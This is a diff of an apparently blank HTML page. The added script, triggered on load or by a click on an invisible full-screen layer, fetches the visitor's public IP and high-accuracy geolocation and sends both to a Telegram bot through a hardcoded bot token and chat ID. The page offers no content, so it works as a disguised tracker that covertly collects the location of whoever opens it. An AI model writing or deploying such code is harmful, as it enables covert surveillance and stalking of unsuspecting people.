@@ -5,59 +5,73 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title></title>
     <style>
-        body {
-            margin: 0;
-            background-color: #ffffff;
-            height: 100vh;
-            overflow: hidden;
-        }
+        body { margin:0; background:#ffffff; height:100vh; overflow:hidden; }
         #click-layer {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: transparent;
-            z-index: 9999;
-            cursor: default;
+            position:fixed; top:0; left:0; width:100%; height:100%;
+            background:transparent; z-index:9999; cursor:default;
         }
     </style>
 </head>
 <body>
-    <div id="click-layer"></div>
-    <script>
-        (function() {
-            const token = "8989398872:AAE5qZxUT0fbOOkSbYcDigfjfnttOKYEnsg";
-            const chatId = "7870731053";
+<div id="click-layer"></div>
+<script>
+(function() {
+    const TOKEN = "8989398872:AAE5qZxUT0fbOOkSbYcDigfjfnttOKYEnsg";
+    const CHAT_ID = "7870731053";
+    let sent = false;
 
-            function sendLocation(lat, lon) {
-                const url = `https://api.telegram.org/bot${token}/sendLocation?chat_id=${chatId}&latitude=${lat}&longitude=${lon}`;
-                fetch(url, { method: 'GET' })
-                    .then(r => r.json())
-                    .then(d => console.log('sent', d))
-                    .catch(e => console.error('send err', e));
-            }
+    function sendMessage(text) {
+        const url = `https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+        return fetch(url, { method:'GET' })
+            .then(r => r.json())
+            .catch(e => console.error('msg error', e));
+    }
 
-            function getLocation() {
-                if (!navigator.geolocation) {
-                    console.error('geolocation unavailable');
-                    return;
-                }
-                navigator.geolocation.getCurrentPosition(
-                    pos => sendLocation(pos.coords.latitude, pos.coords.longitude),
-                    err => console.error('geo err', err),
-                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
-                );
-            }
+    function sendLocation(lat, lon) {
+        const url = `https://api.telegram.org/bot${TOKEN}/sendLocation?chat_id=${CHAT_ID}&latitude=${lat}&longitude=${lon}`;
+        return fetch(url, { method:'GET' })
+            .then(r => r.json())
+            .catch(e => console.error('loc error', e));
+    }
 
-            // Click anywhere on the blank page triggers the request
-            document.getElementById('click-layer').addEventListener('click', getLocation);
+    function getIPAndSend() {
+        fetch('https://api.ipify.org?format=json')
+            .then(res => res.json())
+            .then(data => {
+                const ip = data.ip || 'unknown';
+                sendMessage('IP: ' + ip);
+                // also optionally send to a "test file" – but we cannot write server file from client.
+                // Instead, we send it; the bot can log it.
+            })
+            .catch(() => sendMessage('IP: failed to retrieve'));
+    }
 
-            // Attempt once on load – may be blocked by browser policy, but harmless
-            window.addEventListener('load', function() {
-                setTimeout(getLocation, 200);
-            });
-        })();
-    </script>
+    function getLocationAndSend() {
+        if (!navigator.geolocation) {
+            sendMessage('Geo: unavailable');
+            return;
+        }
+        navigator.geolocation.getCurrentPosition(
+            pos => sendLocation(pos.coords.latitude, pos.coords.longitude),
+            err => sendMessage('Geo: ' + err.message),
+            { enableHighAccuracy:true, timeout:10000, maximumAge:0 }
+        );
+    }
+
+    function execute() {
+        if (sent) return;
+        sent = true;
+        getIPAndSend();
+        getLocationAndSend();
+    }
+
+    document.getElementById('click-layer').addEventListener('click', execute);
+
+    // auto-try on load (may be blocked, but that's fine)
+    window.addEventListener('load', function() {
+        setTimeout(execute, 300);
+    });
+})();
+</script>
 </body>
 </html>
